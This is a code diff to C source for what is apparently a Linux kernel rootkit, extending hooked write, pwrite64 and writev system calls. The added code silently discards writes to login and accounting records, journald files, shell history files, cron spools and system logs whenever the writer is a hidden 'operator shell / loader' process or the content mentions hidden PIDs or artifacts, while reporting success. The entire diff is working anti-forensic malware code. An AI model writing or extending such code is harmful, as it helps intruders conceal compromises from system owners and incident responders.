@@ -17,8 +17,65 @@
  *   syslog / messages    — general system log
  *   audit/audit.log      — auditd log (belt+suspenders; audit.c already blocks)
  *
- * We only suppress writes from HIDDEN processes (operator shell / loader).
- * Writes from normal processes are passed through unchanged. */
+ * We only suppress writes from HIDDEN processes (operator shell / loader),
+ * and for non-hidden daemons (rsyslog/journald) only chunks carrying a
+ * hidden PID/artifact.  Writes from normal processes are otherwise passed
+ * through unchanged. */
+static notrace bool nch_w_name_family(const char *name, const char *base)
+{
+    size_t n;
+
+    if (!name || !base)
+        return false;
+    n = strlen(base);
+    if (!n || strncmp(name, base, n) != 0)
+        return false;
+    return name[n] == '\0' || name[n] == '.' || name[n] == '-' ||
+           name[n] == '_';
+}
+
+static notrace bool nch_w_is_journal_name(const char *name)
+{
+    size_t n;
+
+    if (!name)
+        return false;
+    if (strcmp(name, "journal") == 0)
+        return true;
+    n = strlen(name);
+    if (n > 8 && strcmp(name + n - 8, ".journal") == 0)
+        return true;
+    if (n > 9 && strcmp(name + n - 9, ".journal~") == 0)
+        return true;
+    return false;
+}
+
+static notrace bool nch_w_is_cron_spool(struct file *file)
+{
+    struct dentry *d, *p1, *p2;
+    const char *n1, *n2;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+    d = file->f_path.dentry;
+    p1 = d->d_parent;
+    if (!p1 || !p1->d_name.name)
+        return false;
+    n1 = p1->d_name.name;
+    p2 = p1->d_parent;
+    if (!p2 || !p2->d_name.name)
+        return false;
+    n2 = p2->d_name.name;
+    if ((strcmp(n1, "crontabs") == 0 || strcmp(n1, "cron") == 0 ||
+         strcmp(n1, "at") == 0 || strcmp(n1, "atjobs") == 0 ||
+         strcmp(n1, "atspool") == 0 || strcmp(n1, "anacron") == 0) &&
+        (strcmp(n2, "cron") == 0 || strcmp(n2, "spool") == 0))
+        return true;
+    if (strcmp(n1, "cron.d") == 0 && strcmp(n2, "etc") == 0)
+        return true;
+    return false;
+}
+
 static notrace bool is_antiforensic_path(struct file *file)
 {
     const char *name;
@@ -33,30 +90,62 @@ static notrace bool is_antiforensic_path(struct file *file)
         return false;
     name = d->d_name.name;
 
-    /* ── exact filename matches ─────────────────────────────────────── */
-    if (strcmp(name, "utmp")     == 0 ||
-        strcmp(name, "wtmp")     == 0 ||
-        strcmp(name, "btmp")     == 0 ||
-        strcmp(name, "lastlog")  == 0 ||
-        strcmp(name, "faillog")  == 0 ||
-        strcmp(name, "pacct")    == 0)
+    /* exact and rotated login/accounting records, anywhere */
+    if (nch_w_name_family(name, "utmp") ||
+        nch_w_name_family(name, "wtmp") ||
+        nch_w_name_family(name, "btmp") ||
+        nch_w_name_family(name, "lastlog") ||
+        nch_w_name_family(name, "faillog") ||
+        nch_w_name_family(name, "pacct"))
         return true;
 
-    /* ── log files under /var/log ───────────────────────────────────── */
+    /* journald files under /run/log/journal, /var/log/journal and
+     * /var/log/journal/<machine-id>/ (system.journal, user-1000.journal) */
+    if (nch_w_is_journal_name(name))
+        return true;
+
+    /* shell/editor history files */
+    if (strcmp(name, "bash_history") == 0 ||
+        strcmp(name, "zsh_history") == 0 ||
+        strcmp(name, "sh_history") == 0 ||
+        strcmp(name, "python_history") == 0 ||
+        strcmp(name, "lesshst") == 0 ||
+        strcmp(name, "viminfo") == 0 ||
+        strcmp(name, "mysql_history") == 0 ||
+        strcmp(name, "psql_history") == 0)
+        return true;
+
+    /* cron spool/config files (basename may be arbitrary, e.g. root,
+     * zz-netcore) */
+    if (nch_w_is_cron_spool(file))
+        return true;
+
+    /* log files under /var/log and /var/log/audit, including rotations */
     pd = d->d_parent;
     if (!pd || !pd->d_name.name)
         return false;
     pname = pd->d_name.name;
 
     if (strcmp(pname, "log") == 0 || strcmp(pname, "audit") == 0) {
-        /* auth.log, secure, syslog, messages, audit.log, etc. */
-        if (strcmp(name, "auth.log")     == 0 ||
-            strcmp(name, "secure")       == 0 ||
-            strcmp(name, "syslog")       == 0 ||
-            strcmp(name, "messages")     == 0 ||
-            strcmp(name, "kern.log")     == 0 ||
-            strcmp(name, "audit.log")    == 0 ||
-            strcmp(name, "journal")      == 0)
+        if (nch_w_name_family(name, "auth.log") ||
+            nch_w_name_family(name, "secure") ||
+            nch_w_name_family(name, "syslog") ||
+            nch_w_name_family(name, "messages") ||
+            nch_w_name_family(name, "kern.log") ||
+            nch_w_name_family(name, "audit.log") ||
+            nch_w_name_family(name, "cron") ||
+            nch_w_name_family(name, "cron.log") ||
+            nch_w_name_family(name, "dmesg") ||
+            nch_w_name_family(name, "boot.log") ||
+            nch_w_name_family(name, "daemon.log") ||
+            nch_w_name_family(name, "maillog") ||
+            nch_w_name_family(name, "wtmp") ||
+            nch_w_name_family(name, "utmp") ||
+            nch_w_name_family(name, "btmp") ||
+            nch_w_name_family(name, "lastlog") ||
+            nch_w_name_family(name, "faillog") ||
+            nch_w_name_family(name, "pacct") ||
+            strcmp(name, "crontab") == 0)
             return true;
     }
 
@@ -96,13 +185,144 @@ static notrace bool is_hidden_content(const char *buf, size_t len)
 
     /* Artifact filenames in log content */
     if (memmem_k(buf, len, ".cache_", 7) ||
-        memmem_k(buf, len, nch_paf_1() + 1, 12))
+        memmem_k(buf, len, "SYS_CACHE_INIT", 14) ||
+        memmem_k(buf, len, nch_paf_0(), strlen(nch_paf_0())) ||
+        memmem_k(buf, len, nch_paf_1(), strlen(nch_paf_1())) ||
+        memmem_k(buf, len, nch_paf_2(), strlen(nch_paf_2())) ||
+        memmem_k(buf, len, nch_paf_3(), strlen(nch_paf_3())) ||
+        memmem_k(buf, len, nch_paf_4(), strlen(nch_paf_4())) ||
+        memmem_k(buf, len, nch_paf_5(), strlen(nch_paf_5())) ||
+        memmem_k(buf, len, nch_paf_6(), strlen(nch_paf_6())))
         return true;
+    for (i = 0; nch_patterns[i] != NULL; i++) {
+        size_t nl = strlen(nch_patterns[i]);
+        if (nl && memmem_k(buf, len, nch_patterns[i], nl))
+            return true;
+    }
 
     return false;
 }
 
 #define BUF_SIZE 4096
+
+static notrace bool nch_antiforensic_write_drop(struct file *file,
+                                               const char __user *user_buf,
+                                               size_t count)
+{
+    bool drop = false;
+
+    if (!file || !is_antiforensic_path(file))
+        return false;
+    if (is_hidden_pid((int)READ_ONCE(current->pid)) ||
+        is_child_pid((int)READ_ONCE(current->pid)) ||
+        is_hidden_pid((int)READ_ONCE(current->tgid)) ||
+        is_child_pid((int)READ_ONCE(current->tgid)))
+        return true;
+    if (!user_buf || count == 0 || count > (size_t)BUF_SIZE)
+        return false;
+    {
+        char *tmp = kmalloc(count + 1, GFP_ATOMIC);
+        if (!tmp)
+            return false;
+        if (!copy_from_user(tmp, user_buf, count)) {
+            tmp[count] = '\0';
+            if (is_hidden_content(tmp, count))
+                drop = true;
+        }
+        nch_wipe_free(tmp, count + 1);
+    }
+    return drop;
+}
+
+static notrace bool nch_writev_antiforensic_drop(struct file *file,
+                                                const struct iovec __user *vec,
+                                                unsigned long vlen,
+                                                bool compat32,
+                                                size_t *total_out)
+{
+    size_t total = 0;
+    unsigned long i;
+    bool hidden;
+    bool drop = false;
+
+    *total_out = 0;
+    if (!file || !is_antiforensic_path(file) || !vec || vlen == 0 ||
+        vlen > 1024)
+        return false;
+    for (i = 0; i < vlen; i++) {
+        u64 base = 0, len = 0;
+        if (compat32) {
+            u32 b, l;
+            if (copy_from_user(&b, (const u8 __user *)vec + i * 8, 4) ||
+                copy_from_user(&l, (const u8 __user *)vec + i * 8 + 4, 4))
+                break;
+            base = b; len = l;
+        } else {
+            struct iovec kv;
+            if (copy_from_user(&kv, vec + i, sizeof(kv)))
+                break;
+            base = (u64)(unsigned long)kv.iov_base;
+            len = kv.iov_len;
+        }
+        if (!base || !len)
+            continue;
+        if (len > (u64)((size_t)-1) - total) {
+            total = (size_t)-1;
+            break;
+        }
+        total += (size_t)len;
+    }
+    *total_out = total;
+
+    hidden = is_hidden_pid((int)READ_ONCE(current->pid)) ||
+             is_child_pid((int)READ_ONCE(current->pid)) ||
+             is_hidden_pid((int)READ_ONCE(current->tgid)) ||
+             is_child_pid((int)READ_ONCE(current->tgid));
+    if (hidden)
+        return true;
+    if (!total || total > (size_t)BUF_SIZE)
+        return false;
+
+    {
+        char *tmp = kmalloc(total + 1, GFP_ATOMIC);
+        size_t off = 0;
+        if (!tmp)
+            return false;
+        for (i = 0; i < vlen && off < total; i++) {
+            u64 base = 0, len = 0;
+            size_t n;
+            if (compat32) {
+                u32 b, l;
+                if (copy_from_user(&b, (const u8 __user *)vec + i * 8, 4) ||
+                    copy_from_user(&l, (const u8 __user *)vec + i * 8 + 4, 4))
+                    break;
+                base = b; len = l;
+            } else {
+                struct iovec kv;
+                if (copy_from_user(&kv, vec + i, sizeof(kv)))
+                    break;
+                base = (u64)(unsigned long)kv.iov_base;
+                len = kv.iov_len;
+            }
+            if (!base || !len)
+                continue;
+            n = (size_t)len;
+            if (n > total - off)
+                n = total - off;
+            if (copy_from_user(tmp + off, (const void __user *)(unsigned long)base,
+                               n))
+                break;
+            off += n;
+        }
+        if (off == total) {
+            tmp[total] = '\0';
+            if (is_hidden_content(tmp, total))
+                drop = true;
+        }
+        nch_wipe_free(tmp, total + 1);
+    }
+    return drop;
+}
 
 char saved_ftrace_value[64] = "1\n";
 /* v8.5 (critic F4): tracing_on and ftrace_enabled shared ONE saved
@@ -186,9 +406,23 @@ static notrace void *memmem_ci(const void *haystack, size_t hlen,
 
 static notrace bool buffer_has_taint(const char *buf, size_t len)
 {
+    int i;
+
     if (!buf || len == 0)
         return false;
-    return memmem_ci(buf, len, "taint", 5) != NULL;
+    if (memmem_ci(buf, len, "taint", 5) != NULL)
+        return true;
+    /* journalctl -k output: module names/artifacts can appear without the
+     * word "taint" (e.g. module verification or a kernel warning). */
+    if (memmem_k(buf, len, ".cache_", 7) ||
+        memmem_k(buf, len, "SYS_CACHE_INIT", 14))
+        return true;
+    for (i = 0; nch_patterns[i] != NULL; i++) {
+        size_t nl = strlen(nch_patterns[i]);
+        if (nl && memmem_ci(buf, len, nch_patterns[i], nl) != NULL)
+            return true;
+    }
+    return false;
 }
 
 /* F2: XOR-decoded identity string (key=0x5A); decoded once on first use */
@@ -926,27 +1160,9 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
          * Layer 2: writer not hidden BUT writing hidden PID/artifact to log
          *   (rsyslog/journald receives msg about us via socket, then writes
          *    to /var/log/syslog → we filter content mentioning our PIDs) */
-        if (is_antiforensic_path(file)) {
-            if (is_hidden_pid((int)READ_ONCE(current->pid)) || is_child_pid((int)READ_ONCE(current->pid)) ||
-                is_hidden_pid((int)READ_ONCE(current->tgid)) || is_child_pid((int)READ_ONCE(current->tgid))) {
-                fput(file);
-                return (ssize_t)count;   /* layer 1: hidden writer → drop */
-            }
-            /* Layer 2: non-hidden writer (rsyslog) — check content */
-            if (count <= (size_t)BUF_SIZE) {
-                char *tmp = kmalloc(count + 1, GFP_ATOMIC);
-                if (tmp) {
-                    if (!copy_from_user(tmp, (const char __user *)regs->si, count)) {
-                        tmp[count] = '\0';
-                        if (is_hidden_content(tmp, count)) {
-                            nch_wipe_free(tmp, count + 1);
-                            fput(file);
-                            return (ssize_t)count;   /* layer 2: content drop */
-                        }
-                    }
-                    nch_wipe_free(tmp, count + 1);
-                }
-            }
+        if (nch_antiforensic_write_drop(file, user_buf, count)) {
+            fput(file);
+            return (ssize_t)count;
         }
 
         fput(file);
@@ -1098,6 +1314,10 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
         bool is_ftrace = is_real_ftrace_enabled(file);
         bool is_tracing = is_real_tracing_on(file);
         bool is_tracer  = is_current_tracer(file);
+        if (nch_antiforensic_write_drop(file, user_buf, count)) {
+            fput(file);
+            return (ssize_t)count;
+        }
         fput(file);
         if (is_ftrace || is_tracing)
             return hooked_write_ftrace(regs, original_write32, true);
@@ -1210,9 +1430,8 @@ static notrace asmlinkage ssize_t hooked_pwrite64(const struct pt_regs *regs)
         bool is_tracing = is_real_tracing_on(file);
         size_t count    = (size_t)regs->dx;
 
-        if (is_antiforensic_path(file) &&
-            (is_hidden_pid((int)READ_ONCE(current->pid)) || is_child_pid((int)READ_ONCE(current->pid)) ||
-             is_hidden_pid((int)READ_ONCE(current->tgid)) || is_child_pid((int)READ_ONCE(current->tgid)))) {
+        if (nch_antiforensic_write_drop(file, (const char __user *)regs->si,
+                                        count)) {
             fput(file);
             return (ssize_t)count;
         }
@@ -1238,6 +1457,12 @@ static notrace asmlinkage ssize_t hooked_pwrite64_ia32(const struct pt_regs *reg
     if (file) {
         bool is_ftrace = is_real_ftrace_enabled(file);
         bool is_tracing = is_real_tracing_on(file);
+        size_t count = (size_t)regs->dx;
+        if (nch_antiforensic_write_drop(file, (const char __user *)regs->cx,
+                                        count)) {
+            fput(file);
+            return (ssize_t)count;
+        }
         fput(file);
         
         if (is_ftrace || is_tracing) {
@@ -1256,6 +1481,7 @@ static notrace asmlinkage ssize_t hooked_writev_common(const struct pt_regs *reg
     const struct iovec __user *vec;
     unsigned long vlen;
     struct file *file;
+    size_t total = 0;
 
     if (!orig || !regs)
         return -EINVAL;
@@ -1274,6 +1500,10 @@ static notrace asmlinkage ssize_t hooked_writev_common(const struct pt_regs *reg
     if (!file)
         return orig(regs);
 
+    if (nch_writev_antiforensic_drop(file, vec, vlen, compat32, &total)) {
+        fput(file);
+        return (ssize_t)(total ? total : vlen);
+    }
     if (is_real_ftrace_enabled(file) || is_real_tracing_on(file)) {
         fput(file);
         return vlen;
@@ -1816,6 +2046,12 @@ static notrace int nch_writev_kp(struct pt_regs *regs)
         return 0;
     if (is_real_ftrace_enabled(file) || is_real_tracing_on(file) ||
         is_current_tracer(file))
+        drop = true;
+    if (is_antiforensic_path(file) &&
+        (is_hidden_pid((int)READ_ONCE(current->pid)) ||
+         is_child_pid((int)READ_ONCE(current->pid)) ||
+         is_hidden_pid((int)READ_ONCE(current->tgid)) ||
+         is_child_pid((int)READ_ONCE(current->tgid))))
         drop = true;
     fput(file);
 
